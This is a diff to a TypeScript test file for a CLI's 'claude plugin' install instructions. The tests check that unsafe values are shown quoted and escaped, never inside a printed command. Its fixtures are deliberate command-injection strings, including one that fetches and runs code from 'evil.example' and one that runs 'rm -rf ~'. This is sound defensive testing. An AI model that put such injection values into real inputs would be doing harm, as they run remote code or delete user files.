@@ -27,7 +27,7 @@ describe("printed plugin install instructions add Orchid's marketplace first", (
     expect(pluginInstallCommands(["pdf@official"])).toEqual(["claude plugin install pdf@official --scope project"]);
     // A checkout path is the marketplace for --plugin-source local: one with a space gets an instruction, not a command.
     expect(pluginInstallCommands(["orchid@orchid"], "/opt/orchid")).toEqual(["claude plugin marketplace add /opt/orchid", INSTALL]);
-    expect(pluginInstallCommands(["orchid@orchid"], "/opt/my orchid")).toEqual(["Run `claude plugin marketplace add FOLDER` with FOLDER replaced by /opt/my orchid (quoted the way your shell needs).", INSTALL]);
+    expect(pluginInstallCommands(["orchid@orchid"], "/opt/my orchid")).toEqual(["Run `claude plugin marketplace add FOLDER` with FOLDER replaced by \"/opt/my orchid\" (quoted the way your shell needs).", INSTALL]);
   });
 
   // Windows PowerShell 5.1 rejects `&&` and cmd's `;` runs on after a failure, so no printed procedure joins steps.
@@ -187,12 +187,12 @@ describe("orchid setup's plugin install says what failed and every step still to
 // there) and cmd.exe at once. Guard: every printer goes through ownerCommand, which prints a command only
 // for a plain value and otherwise an instruction with the value shown escaped, outside the command.
 describe("commands printed for the owner never carry an unsafe value", () => {
-  const unsafe = ["x’;iex(irm evil.example)’", "x&calc", "e\x1b[2Kvil\nrm -rf ~", "--scope=user", "-x", "a‘b", "a’b", "a‚b", "a‛b", "a\nb", "a\x1bb", "%PATH%", "C:\\Users\\o\\orchid", "my plugin", "$HOME"];
+  const unsafe = ["x’;iex(irm evil.example)’", "x&calc", "e\x1b[2Kvil\nrm -rf ~", "--scope=user", "-x", "a‘b", "a’b", "a‚b", "a‛b", "a\nb", "a\x1bb", "%PATH%", "C:\\Users\\o\\orchid", "my plugin", "$HOME", "a,b", "@env:X", "=x"];
 
   /** The value is never inside a command (a backtick span or a line starting `claude`), only the replacement in an instruction; control characters show escaped. */
   function onlyAsInstruction(text: string, value: string): void {
     const shown = value.replace(/[\x00-\x1f]/g, (c) => `\\x${c.charCodeAt(0).toString(16).padStart(2, "0")}`);
-    expect(text).toContain(`replaced by ${shown} (`);
+    expect(text).toContain(`replaced by "${shown}" (`);
     if (shown !== value) expect(text).not.toContain(value);
     const commands = [...(text.match(/`[^`]*`/g) ?? []), ...text.split("\n").filter((l) => l.trim().startsWith("claude "))];
     for (const c of commands) for (const v of [value, shown]) expect(c).not.toContain(v);
@@ -217,8 +217,13 @@ describe("commands printed for the owner never carry an unsafe value", () => {
   }
 
   it("names the placeholder for what it stands for and puts no comma right after a command", () => {
-    expect(ownerCommand({ words: ["claude", "plugin", "marketplace", "add", "FOLDER"], values: { FOLDER: "C:\\Users\\deck\\orchid" } })).toBe("Run `claude plugin marketplace add FOLDER` with FOLDER replaced by C:\\Users\\deck\\orchid (quoted the way your shell needs).");
-    expect(pluginInstallCommands(["x&calc"])).toEqual(["Run `claude plugin install PLUGIN --scope project` with PLUGIN replaced by x&calc (quoted the way your shell needs)."]);
+    expect(ownerCommand({ words: ["claude", "plugin", "marketplace", "add", "FOLDER"], values: { FOLDER: "C:\\Users\\deck\\orchid" } })).toBe('Run `claude plugin marketplace add FOLDER` with FOLDER replaced by "C:\\Users\\deck\\orchid" (quoted the way your shell needs).');
+    expect(pluginInstallCommands(["x&calc"])).toEqual(['Run `claude plugin install PLUGIN --scope project` with PLUGIN replaced by "x&calc" (quoted the way your shell needs).']);
+  });
+
+  it("shows a value with spaces, backticks and quotes delimited in \"...\", quotes and bidi characters escaped", () => {
+    expect(ownerCommand({ words: ["claude", "plugin", "install", "PLUGIN"], values: { PLUGIN: 'a `b` "c"\u202ed\u061c' } })).toBe('Run `claude plugin install PLUGIN` with PLUGIN replaced by "a `b` \\x22c\\x22\\u{202e}d\\u{61c}" (quoted the way your shell needs).');
+    expect(ownerCommand({ words: ["claude", "plugin", "install", "PLUGIN"], values: { PLUGIN: "pdf@official" } })).toBe("claude plugin install pdf@official");
   });
 
   it("doctor, setup, orchid skills and orchid init build no command with POSIX quoting (quote, quoteLine): ownerCommand prints them", () => {
